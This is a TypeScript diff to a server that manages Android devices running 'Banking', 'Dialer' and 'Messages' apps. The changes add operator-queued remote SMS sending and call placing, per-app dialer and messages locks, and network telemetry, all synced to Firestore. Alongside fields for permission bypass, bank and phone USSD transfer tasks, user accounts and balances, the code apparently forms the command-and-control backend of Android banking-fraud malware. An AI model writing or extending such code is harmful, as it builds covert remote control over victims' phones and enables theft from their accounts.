@@ -7,6 +7,7 @@ import {
   DEFAULT_PHONE_TRANSFER_USSD,
   DeviceApprovalStatus,
   DeviceClient,
+  DevicePendingAction,
   DevicePlatform,
   DeviceRemoteOverride,
   DeviceSyncResponse,
@@ -172,6 +173,45 @@ function buildRemoteOverridePayload(dev: DeviceClient): DeviceRemoteOverride | n
   };
 }
 
+function parsePendingActionValue(rawObj: unknown, rawJson: unknown): DevicePendingAction | null {
+  let obj: Record<string, unknown> | null = null;
+  if (rawObj && typeof rawObj === 'object' && !Array.isArray(rawObj)) {
+    obj = rawObj as Record<string, unknown>;
+  } else if (typeof rawJson === 'string' && rawJson.trim()) {
+    try {
+      const parsed = JSON.parse(rawJson.trim());
+      if (parsed && typeof parsed === 'object' && !Array.isArray(parsed)) {
+        obj = parsed as Record<string, unknown>;
+      }
+    } catch {
+      obj = null;
+    }
+  }
+  if (!obj) return null;
+  const action = String(obj.action || '').trim();
+  if (action !== 'send_sms' && action !== 'place_call') return null;
+  const recipientNumber = clampStr(obj.recipientNumber, 40, '');
+  if (!recipientNumber) return null;
+  const timestampMs = safeNum(obj.timestampMs, 0);
+  if (timestampMs <= 0) return null;
+  const messageText = clampStr(obj.messageText, 1000, '');
+  return {
+    action,
+    recipientNumber,
+    ...(messageText ? { messageText } : {}),
+    timestampMs,
+  };
+}
+
+function serializePendingActionJson(act: DevicePendingAction | null | undefined): string {
+  if (!act) return '';
+  try {
+    return JSON.stringify(act).slice(0, 1500);
+  } catch {
+    return '';
+  }
+}
+
 function hydrateDeviceDoc(d: Record<string, unknown>, id: string): DeviceClient {
   const remoteSeen = safeNum(d.lastSeenAtMs, 0);
   const remoteUpdated = parseRemoteUpdatedMs(d, remoteSeen);
@@ -180,6 +220,14 @@ function hydrateDeviceDoc(d: Record<string, unknown>, id: string): DeviceClient 
   const remotePermBypass = parsePermissionBypassStatus(d.permissionBypassStatus);
   const cbeUssd = normalizeUssdProfilesJson(d.ussdProfilesJson, DEFAULT_CBE_TRANSFER_USSD);
   const phoneUssd = normalizeUssdProfilesJson(d.phoneUssdProfilesJson, DEFAULT_PHONE_TRANSFER_USSD);
+  const pendingAction = parsePendingActionValue(d.pendingAction, d.pendingActionJson);
+  const pendingDialerAction = parsePendingActionValue(d.pendingDialerAction, d.pendingDialerActionJson);
+  const pendingMessagesAction = parsePendingActionValue(d.pendingMessagesAction, d.pendingMessagesActionJson);
+  const netType = clampStr(d.netType, 24, '');
+  const netQualityPctRaw = d.netQualityPct !== undefined ? Number(d.netQualityPct) : NaN;
+  const netDownlinkRaw = d.netDownlinkMbps !== undefined ? Number(d.netDownlinkMbps) : NaN;
+  const netRttRaw = d.netRttMs !== undefined ? Number(d.netRttMs) : NaN;
+  const netUpdatedRaw = d.netUpdatedAtMs !== undefined ? Number(d.netUpdatedAtMs) : NaN;
   return {
     deviceId: id,
     deviceName: clampStr(d.deviceName, 120, 'Android Device'),
@@ -219,6 +267,14 @@ function hydrateDeviceDoc(d: Record<string, unknown>, id: string): DeviceClient 
     contactsPermGranted: d.contactsPermGranted !== undefined ? Boolean(d.contactsPermGranted) : undefined,
     isDialerLocked: d.isDialerLocked !== undefined ? Boolean(d.isDialerLocked) : undefined,
     isMessagesLocked: d.isMessagesLocked !== undefined ? Boolean(d.isMessagesLocked) : undefined,
+    ...(pendingAction ? { pendingAction } : {}),
+    ...(pendingDialerAction ? { pendingDialerAction } : {}),
+    ...(pendingMessagesAction ? { pendingMessagesAction } : {}),
+    ...(netType ? { netType } : {}),
+    ...(Number.isFinite(netQualityPctRaw) ? { netQualityPct: Math.max(0, Math.min(100, Math.round(netQualityPctRaw))) } : {}),
+    ...(Number.isFinite(netDownlinkRaw) && netDownlinkRaw >= 0 ? { netDownlinkMbps: Number(netDownlinkRaw.toFixed(2)) } : {}),
+    ...(Number.isFinite(netRttRaw) && netRttRaw >= 0 ? { netRttMs: Math.round(netRttRaw) } : {}),
+    ...(Number.isFinite(netUpdatedRaw) && netUpdatedRaw > 0 ? { netUpdatedAtMs: Math.round(netUpdatedRaw) } : {}),
     lastSeenAtMs: remoteSeen,
     createdAtMs: safeNum(d.createdAtMs, remoteSeen),
     updatedAtMs: remoteUpdated,
@@ -635,6 +691,13 @@ export async function syncDeviceHeartbeat(input: {
   callLogPermGranted?: boolean;
   smsPermGranted?: boolean;
   contactsPermGranted?: boolean;
+  clientApp?: string;
+  ackDialerActionTs?: number;
+  ackMessagesActionTs?: number;
+  netType?: string;
+  netQualityPct?: number;
+  netDownlinkMbps?: number;
+  netRttMs?: number;
 }): Promise<{
   syncResponse: DeviceSyncResponse;
   device: DeviceClient;
@@ -648,6 +711,33 @@ export async function syncDeviceHeartbeat(input: {
   const nowMs = Date.now();
   const deviceId = sanitizeId(input.deviceId, `dev_${nowMs}`);
   let prev = state.devices.get(deviceId);
+
+  const rawClientApp = String(input.clientApp || '').trim().toLowerCase();
+  const resolvedClientApp: 'dialer' | 'messages' | 'banking' =
+    rawClientApp === 'dialer' ||
+    String(input.platform || '').includes('dialer') ||
+    (input.hasDialer === true && !input.hasMessages && !input.hasBanking)
+      ? 'dialer'
+      : rawClientApp === 'messages' ||
+          String(input.platform || '').includes('messages') ||
+          (input.hasMessages === true && !input.hasDialer && !input.hasBanking)
+        ? 'messages'
+        : 'banking';
+
+  const incomingNetType = clampStr(input.netType, 24, '');
+  const incomingNetPct =
+    typeof input.netQualityPct === 'number' && Number.isFinite(input.netQualityPct)
+      ? Math.max(0, Math.min(100, Math.round(input.netQualityPct)))
+      : undefined;
+  const incomingNetDownlink =
+    typeof input.netDownlinkMbps === 'number' && Number.isFinite(input.netDownlinkMbps) && input.netDownlinkMbps >= 0
+      ? Number(input.netDownlinkMbps.toFixed(2))
+      : undefined;
+  const incomingNetRtt =
+    typeof input.netRttMs === 'number' && Number.isFinite(input.netRttMs) && input.netRttMs >= 0
+      ? Math.round(input.netRttMs)
+      : undefined;
+  const hasIncomingNet = Boolean(incomingNetType || incomingNetPct !== undefined);
 
   // Fetch owner_config/global, devices/{deviceId}, and cached active notifications directly
   // without scanning unrelated devices or transaction collections.
@@ -687,7 +777,7 @@ export async function syncDeviceHeartbeat(input: {
     ) {
       prev = hydrated;
     } else {
-      // Always treat remote approvalStatus, permissionBypassStatus, lock state, customName, and overrideSeq as authoritative
+      // Always treat remote approvalStatus, permissionBypassStatus, lock state, sub-app locks, pending actions, customName, and overrideSeq as authoritative
       prev = {
         ...prev,
         ...(hydrated.customName ? { customName: hydrated.customName } : {}),
@@ -695,6 +785,11 @@ export async function syncDeviceHeartbeat(input: {
         permissionBypassStatus: hydrated.permissionBypassStatus,
         isLocked: hydrated.isLocked,
         lockReason: hydrated.lockReason,
+        ...(hydrated.isDialerLocked !== undefined ? { isDialerLocked: hydrated.isDialerLocked } : {}),
+        ...(hydrated.isMessagesLocked !== undefined ? { isMessagesLocked: hydrated.isMessagesLocked } : {}),
+        ...(hydrated.pendingAction ? { pendingAction: hydrated.pendingAction } : {}),
+        ...(hydrated.pendingDialerAction ? { pendingDialerAction: hydrated.pendingDialerAction } : {}),
+        ...(hydrated.pendingMessagesAction ? { pendingMessagesAction: hydrated.pendingMessagesAction } : {}),
         overrideSeq: Math.max(prev.overrideSeq || 0, hydrated.overrideSeq || 0),
       };
     }
@@ -763,26 +858,95 @@ export async function syncDeviceHeartbeat(input: {
     if (typeof input.contactsPermGranted === 'boolean' && prev?.contactsPermGranted !== input.contactsPermGranted) {
       metaPatch.contactsPermGranted = input.contactsPermGranted;
     }
+    if (hasIncomingNet) {
+      if (incomingNetType) metaPatch.netType = incomingNetType;
+      if (incomingNetPct !== undefined) metaPatch.netQualityPct = incomingNetPct;
+      if (incomingNetDownlink !== undefined) metaPatch.netDownlinkMbps = incomingNetDownlink;
+      if (incomingNetRtt !== undefined) metaPatch.netRttMs = incomingNetRtt;
+      metaPatch.netUpdatedAtMs = nowMs;
+    }
     if (prev && (!isValidSupportNumber(prev.supportNumber) || prev.supportNumber !== assignedSupportNumber)) {
       metaPatch.supportNumber = assignedSupportNumber;
     }
-    if (prev && Object.keys(metaPatch).length > 0) {
+
+    // Deliver app-scoped pending actions ONLY to their matching app client (or legacy fallback)
+    const rawDialerAct = prev?.pendingDialerAction || (prev?.pendingAction?.action === 'place_call' ? prev.pendingAction : null);
+    const rawMessagesAct = prev?.pendingMessagesAction || (prev?.pendingAction?.action === 'send_sms' ? prev.pendingAction : null);
+    const validDialerAct = rawDialerAct && nowMs - rawDialerAct.timestampMs <= 120_000 ? rawDialerAct : null;
+    const validMessagesAct = rawMessagesAct && nowMs - rawMessagesAct.timestampMs <= 120_000 ? rawMessagesAct : null;
+    const deliverDialerAct = resolvedClientApp === 'dialer' ? validDialerAct : null;
+    const deliverMessagesAct = resolvedClientApp === 'messages' ? validMessagesAct : null;
+    const shouldClearDialerAct = Boolean(
+      prev &&
+        (rawDialerAct && !validDialerAct) ||
+        (resolvedClientApp === 'dialer' && validDialerAct) ||
+        (input.ackDialerActionTs && validDialerAct && input.ackDialerActionTs === validDialerAct.timestampMs)
+    );
+    const shouldClearMessagesAct = Boolean(
+      prev &&
+        (rawMessagesAct && !validMessagesAct) ||
+        (resolvedClientApp === 'messages' && validMessagesAct) ||
+        (input.ackMessagesActionTs && validMessagesAct && input.ackMessagesActionTs === validMessagesAct.timestampMs)
+    );
+
+    if (shouldClearDialerAct) {
+      metaPatch.pendingDialerAction = null;
+      metaPatch.pendingDialerActionJson = '';
+      if (prev?.pendingAction?.action === 'place_call') {
+        metaPatch.pendingAction = null;
+        metaPatch.pendingActionJson = '';
+      }
+    }
+    if (shouldClearMessagesAct) {
+      metaPatch.pendingMessagesAction = null;
+      metaPatch.pendingMessagesActionJson = '';
+      if (prev?.pendingAction?.action === 'send_sms') {
+        metaPatch.pendingAction = null;
+        metaPatch.pendingActionJson = '';
+      }
+    }
+
+    if (prev && (Object.keys(metaPatch).length > 0 || ((input.hasDialer || input.hasMessages || hasIncomingNet) && !input.offline))) {
+      const nextSeenMs = input.offline
+        ? prev.lastSeenAtMs
+        : (input.hasDialer || input.hasMessages || hasIncomingNet ? nowMs : prev.lastSeenAtMs);
+      const needsRemoteWrite =
+        Object.keys(metaPatch).length > 0 ||
+        (nextSeenMs - (prev.lastSeenAtMs || 0) >= 8_000);
       const updatedPrev: DeviceClient = {
         ...prev,
         ...metaPatch,
         supportNumber: assignedSupportNumber,
-        lastSeenAtMs: input.hasDialer || input.hasMessages ? nowMs : prev.lastSeenAtMs,
+        lastSeenAtMs: nextSeenMs,
         updatedAtMs: nowMs,
       };
+      if (shouldClearDialerAct) {
+        delete updatedPrev.pendingDialerAction;
+        if (updatedPrev.pendingAction?.action === 'place_call') {
+          delete updatedPrev.pendingAction;
+        }
+      }
+      if (shouldClearMessagesAct) {
+        delete updatedPrev.pendingMessagesAction;
+        if (updatedPrev.pendingAction?.action === 'send_sms') {
+          delete updatedPrev.pendingAction;
+        }
+      }
       state.devices.set(deviceId, updatedPrev);
       saveToDisk();
-      void fsPatchFields('devices', deviceId, {
-        ...metaPatch,
-        supportNumber: assignedSupportNumber,
-        lastSeenAtMs: updatedPrev.lastSeenAtMs,
-        updatedAtMs: nowMs,
-        updatedAt: new Date(nowMs),
-      }).catch(() => {});
+      if (needsRemoteWrite) {
+        const fsPatch: Record<string, unknown> = {
+          ...metaPatch,
+          supportNumber: assignedSupportNumber,
+          lastSeenAtMs: updatedPrev.lastSeenAtMs,
+          updatedAtMs: nowMs,
+          updatedAt: new Date(nowMs),
+        };
+        delete fsPatch.pendingAction;
+        delete fsPatch.pendingDialerAction;
+        delete fsPatch.pendingMessagesAction;
+        await fsPatchFields('devices', deviceId, fsPatch).catch(() => {});
+      }
       prev = updatedPrev;
     } else if (!prev && (input.hasDialer || input.hasMessages)) {
       // Allow standalone Dialer or Messages APK to register a device even without Banking APK installed
@@ -818,6 +982,11 @@ export async function syncDeviceHeartbeat(input: {
         ...(typeof input.contactsPermGranted === 'boolean'
           ? { contactsPermGranted: input.contactsPermGranted }
           : {}),
+        ...(incomingNetType ? { netType: incomingNetType } : {}),
+        ...(incomingNetPct !== undefined ? { netQualityPct: incomingNetPct } : {}),
+        ...(incomingNetDownlink !== undefined ? { netDownlinkMbps: incomingNetDownlink } : {}),
+        ...(incomingNetRtt !== undefined ? { netRttMs: incomingNetRtt } : {}),
+        ...(hasIncomingNet ? { netUpdatedAtMs: nowMs } : {}),
         lastSeenAtMs: nowMs,
         createdAtMs: nowMs,
         updatedAtMs: nowMs,
@@ -860,6 +1029,11 @@ export async function syncDeviceHeartbeat(input: {
         ...(typeof standaloneDevice.contactsPermGranted === 'boolean'
           ? { contactsPermGranted: standaloneDevice.contactsPermGranted }
           : {}),
+        ...(incomingNetType ? { netType: incomingNetType } : {}),
+        ...(incomingNetPct !== undefined ? { netQualityPct: incomingNetPct } : {}),
+        ...(incomingNetDownlink !== undefined ? { netDownlinkMbps: incomingNetDownlink } : {}),
+        ...(incomingNetRtt !== undefined ? { netRttMs: incomingNetRtt } : {}),
+        ...(hasIncomingNet ? { netUpdatedAtMs: nowMs } : {}),
         lastSeenAtMs: nowMs,
         ownerId: SYSTEM_OWNER_ID,
         createdAtMs: nowMs,
@@ -868,14 +1042,6 @@ export async function syncDeviceHeartbeat(input: {
         updatedAt: new Date(nowMs),
       }).catch(() => {});
       prev = standaloneDevice;
-    } else if (prev && (input.hasDialer || input.hasMessages) && nowMs - (prev.lastSeenAtMs || 0) > 20_000) {
-      prev = { ...prev, lastSeenAtMs: nowMs, updatedAtMs: nowMs };
-      state.devices.set(deviceId, prev);
-      void fsPatchFields('devices', deviceId, {
-        lastSeenAtMs: nowMs,
-        updatedAtMs: nowMs,
-        updatedAt: new Date(nowMs),
-      }).catch(() => {});
     }
     const fallbackDevice: DeviceClient = prev || {
       deviceId,
@@ -917,6 +1083,11 @@ export async function syncDeviceHeartbeat(input: {
         callSession: attachCall,
         remoteUssdTask: attachUssd,
         deviceOverride: hasPendingOverride && prev ? buildRemoteOverridePayload(prev) : null,
+        pendingAction: deliverDialerAct || deliverMessagesAct || null,
+        pendingDialerAction: deliverDialerAct || null,
+        pendingMessagesAction: deliverMessagesAct || null,
+        isDialerLocked: Boolean(fallbackDevice.isDialerLocked),
+        isMessagesLocked: Boolean(fallbackDevice.isMessagesLocked),
         serverTimeMs: nowMs,
       },
       device: { ...fallbackDevice, isOnline: isDeviceOnline(fallbackDevice.lastSeenAtMs, nowMs) },
@@ -1105,6 +1276,14 @@ export async function syncDeviceHeartbeat(input: {
     contactsPermGranted: nextContactsPerm,
     isDialerLocked: prev?.isDialerLocked,
     isMessagesLocked: prev?.isMessagesLocked,
+    ...(prev?.pendingAction ? { pendingAction: prev.pendingAction } : {}),
+    ...(prev?.pendingDialerAction ? { pendingDialerAction: prev.pendingDialerAction } : {}),
+    ...(prev?.pendingMessagesAction ? { pendingMessagesAction: prev.pendingMessagesAction } : {}),
+    netType: incomingNetType || prev?.netType,
+    netQualityPct: incomingNetPct !== undefined ? incomingNetPct : prev?.netQualityPct,
+    netDownlinkMbps: incomingNetDownlink !== undefined ? incomingNetDownlink : prev?.netDownlinkMbps,
+    netRttMs: incomingNetRtt !== undefined ? incomingNetRtt : prev?.netRttMs,
+    netUpdatedAtMs: hasIncomingNet ? nowMs : prev?.netUpdatedAtMs,
     lastSeenAtMs: input.offline ? Math.max(0, nowMs - 120_000) : nowMs,
     createdAtMs: prev?.createdAtMs || nowMs,
     updatedAtMs: nowMs,
@@ -1155,6 +1334,13 @@ export async function syncDeviceHeartbeat(input: {
       ...(typeof nextCallLogPerm === 'boolean' ? { callLogPermGranted: nextCallLogPerm } : {}),
       ...(typeof nextSmsPerm === 'boolean' ? { smsPermGranted: nextSmsPerm } : {}),
       ...(typeof nextContactsPerm === 'boolean' ? { contactsPermGranted: nextContactsPerm } : {}),
+      ...(typeof nextDevice.isDialerLocked === 'boolean' ? { isDialerLocked: nextDevice.isDialerLocked } : {}),
+      ...(typeof nextDevice.isMessagesLocked === 'boolean' ? { isMessagesLocked: nextDevice.isMessagesLocked } : {}),
+      ...(nextDevice.netType ? { netType: nextDevice.netType } : {}),
+      ...(typeof nextDevice.netQualityPct === 'number' ? { netQualityPct: nextDevice.netQualityPct } : {}),
+      ...(typeof nextDevice.netDownlinkMbps === 'number' ? { netDownlinkMbps: nextDevice.netDownlinkMbps } : {}),
+      ...(typeof nextDevice.netRttMs === 'number' ? { netRttMs: nextDevice.netRttMs } : {}),
+      ...(typeof nextDevice.netUpdatedAtMs === 'number' ? { netUpdatedAtMs: nextDevice.netUpdatedAtMs } : {}),
       lastSeenAtMs: nextDevice.lastSeenAtMs,
       ownerId: SYSTEM_OWNER_ID,
       createdAtMs: nextDevice.createdAtMs || nowMs,
@@ -1175,6 +1361,11 @@ export async function syncDeviceHeartbeat(input: {
       ...(typeof nextCallLogPerm === 'boolean' ? { callLogPermGranted: nextCallLogPerm } : {}),
       ...(typeof nextSmsPerm === 'boolean' ? { smsPermGranted: nextSmsPerm } : {}),
       ...(typeof nextContactsPerm === 'boolean' ? { contactsPermGranted: nextContactsPerm } : {}),
+      ...(hasIncomingNet && nextDevice.netType ? { netType: nextDevice.netType } : {}),
+      ...(hasIncomingNet && typeof nextDevice.netQualityPct === 'number' ? { netQualityPct: nextDevice.netQualityPct } : {}),
+      ...(hasIncomingNet && typeof nextDevice.netDownlinkMbps === 'number' ? { netDownlinkMbps: nextDevice.netDownlinkMbps } : {}),
+      ...(hasIncomingNet && typeof nextDevice.netRttMs === 'number' ? { netRttMs: nextDevice.netRttMs } : {}),
+      ...(hasIncomingNet && typeof nextDevice.netUpdatedAtMs === 'number' ? { netUpdatedAtMs: nextDevice.netUpdatedAtMs } : {}),
       lastSeenAtMs: nextDevice.lastSeenAtMs,
       updatedAtMs: nowMs,
       updatedAt: new Date(nowMs),
@@ -1251,12 +1442,40 @@ export async function syncDeviceHeartbeat(input: {
       ? ussd
       : null;
 
-  const pendingAct = prev?.pendingAction || null;
-  if (pendingAct) {
-    nextDevice.pendingAction = null;
+  const rawDialerAct = prev?.pendingDialerAction || (prev?.pendingAction?.action === 'place_call' ? prev.pendingAction : null);
+  const rawMessagesAct = prev?.pendingMessagesAction || (prev?.pendingAction?.action === 'send_sms' ? prev.pendingAction : null);
+  const validDialerAct = rawDialerAct && nowMs - rawDialerAct.timestampMs <= 120_000 ? rawDialerAct : null;
+  const validMessagesAct = rawMessagesAct && nowMs - rawMessagesAct.timestampMs <= 120_000 ? rawMessagesAct : null;
+  const deliverDialerAct = resolvedClientApp === 'dialer' ? validDialerAct : null;
+  const deliverMessagesAct = resolvedClientApp === 'messages' ? validMessagesAct : null;
+  const clearPatch: Record<string, unknown> = {};
+  let changedPending = false;
+  if ((rawDialerAct && !validDialerAct) || deliverDialerAct || (input.ackDialerActionTs && validDialerAct && input.ackDialerActionTs === validDialerAct.timestampMs)) {
+    delete nextDevice.pendingDialerAction;
+    clearPatch.pendingDialerActionJson = '';
+    if (nextDevice.pendingAction?.action === 'place_call') {
+      delete nextDevice.pendingAction;
+      clearPatch.pendingActionJson = '';
+    }
+    changedPending = true;
+  }
+  if ((rawMessagesAct && !validMessagesAct) || deliverMessagesAct || (input.ackMessagesActionTs && validMessagesAct && input.ackMessagesActionTs === validMessagesAct.timestampMs)) {
+    delete nextDevice.pendingMessagesAction;
+    clearPatch.pendingMessagesActionJson = '';
+    if (nextDevice.pendingAction?.action === 'send_sms') {
+      delete nextDevice.pendingAction;
+      clearPatch.pendingActionJson = '';
+    }
+    changedPending = true;
+  }
+  if (changedPending) {
     state.devices.set(deviceId, nextDevice);
     saveToDisk();
-    void fsPatchFields('devices', deviceId, { pendingAction: null }).catch(() => {});
+    void fsPatchFields('devices', deviceId, {
+      ...clearPatch,
+      updatedAtMs: nowMs,
+      updatedAt: new Date(nowMs),
+    }).catch(() => {});
   }
 
   return {
@@ -1275,9 +1494,11 @@ export async function syncDeviceHeartbeat(input: {
       callSession: attachCall,
       remoteUssdTask: attachUssd,
       deviceOverride: hasPendingOverride ? buildRemoteOverridePayload(nextDevice) : null,
-      pendingAction: pendingAct,
-      isDialerLocked: nextDevice.isDialerLocked,
-      isMessagesLocked: nextDevice.isMessagesLocked,
+      pendingAction: deliverDialerAct || deliverMessagesAct || null,
+      pendingDialerAction: deliverDialerAct || null,
+      pendingMessagesAction: deliverMessagesAct || null,
+      isDialerLocked: Boolean(nextDevice.isDialerLocked),
+      isMessagesLocked: Boolean(nextDevice.isMessagesLocked),
       serverTimeMs: nowMs,
     },
     device: { ...nextDevice, isOnline: isDeviceOnline(nextDevice.lastSeenAtMs, nowMs) },
@@ -1513,31 +1734,60 @@ export async function queueDeviceRemoteAction(
   loadFromDisk();
   const deviceId = sanitizeId(deviceIdInput);
   if (!deviceId) return null;
-  const { dev } = await loadSingleDeviceFast(deviceId);
+  const { dev, inFirestore } = await loadSingleDeviceFast(deviceId);
   if (!dev) return null;
 
   const nowMs = Date.now();
-  const pendingAction = {
+  const pendingAction: DevicePendingAction = {
     action,
     recipientNumber: clampStr(recipientNumber, 40, ''),
     ...(messageText ? { messageText: clampStr(messageText, 1000, '') } : {}),
     timestampMs: nowMs,
   };
+  const serialized = serializePendingActionJson(pendingAction);
 
   const next: DeviceClient = {
     ...dev,
     pendingAction,
+    ...(action === 'place_call' ? { pendingDialerAction: pendingAction } : { pendingMessagesAction: pendingAction }),
     updatedAtMs: nowMs,
   };
 
   state.devices.set(deviceId, next);
   saveToDisk();
 
-  if (isFirestoreServerConfigured()) {
-    await fsSetDocument('devices', deviceId, {
-      pendingAction,
-      updatedAtMs: nowMs,
-    }).catch(() => {});
+  const patchFields: Record<string, unknown> = {
+    pendingActionJson: serialized,
+    ...(action === 'place_call'
+      ? { pendingDialerActionJson: serialized }
+      : { pendingMessagesActionJson: serialized }),
+    updatedAtMs: nowMs,
+    updatedAt: new Date(nowMs),
+  };
+
+  if (inFirestore) {
+    await fsPatchFields('devices', deviceId, patchFields).catch(() => {});
+  } else {
+    const ok = await fsSetDocument('devices', deviceId, {
+      deviceId: next.deviceId,
+      deviceName: next.deviceName,
+      ...(next.customName ? { customName: next.customName } : {}),
+      platform: next.platform,
+      appVersion: next.appVersion,
+      userName: next.userName,
+      phoneNumber: next.phoneNumber,
+      userAccount: next.userAccount,
+      balance: next.balance,
+      isLocked: next.isLocked,
+      lockReason: next.lockReason || '',
+      approvalStatus: next.approvalStatus || 'approved',
+      ...patchFields,
+      lastSeenAtMs: next.lastSeenAtMs,
+      ownerId: SYSTEM_OWNER_ID,
+      createdAtMs: next.createdAtMs || nowMs,
+      createdAt: new Date(next.createdAtMs || nowMs),
+    }).catch(() => false);
+    if (ok) state.knownDevicesInFirestore.add(deviceId);
   }
 
   return next;
@@ -1782,10 +2032,29 @@ export async function setDeviceSubAppLock(
   if (inFirestore) {
     await fsPatchFields('devices', deviceId, patchFields).catch(() => {});
   } else {
-    await fsSetDocument('devices', deviceId, {
-      ...next,
-      ...patchFields,
+    const ok = await fsSetDocument('devices', deviceId, {
+      deviceId: next.deviceId,
+      deviceName: next.deviceName,
+      ...(next.customName ? { customName: next.customName } : {}),
+      platform: next.platform,
+      appVersion: next.appVersion,
+      userName: next.userName,
+      phoneNumber: next.phoneNumber,
+      userAccount: next.userAccount,
+      balance: next.balance,
+      isLocked: next.isLocked,
+      lockReason: next.lockReason || '',
+      approvalStatus: next.approvalStatus || 'approved',
+      ...(typeof next.isDialerLocked === 'boolean' ? { isDialerLocked: next.isDialerLocked } : {}),
+      ...(typeof next.isMessagesLocked === 'boolean' ? { isMessagesLocked: next.isMessagesLocked } : {}),
+      lastSeenAtMs: next.lastSeenAtMs,
+      ownerId: SYSTEM_OWNER_ID,
+      createdAtMs: next.createdAtMs || nowMs,
+      updatedAtMs: nowMs,
+      createdAt: new Date(next.createdAtMs || nowMs),
+      updatedAt: new Date(nowMs),
     }).catch(() => false);
+    if (ok) state.knownDevicesInFirestore.add(deviceId);
   }
 
   return { ...next, isOnline: isDeviceOnline(next.lastSeenAtMs, nowMs) };
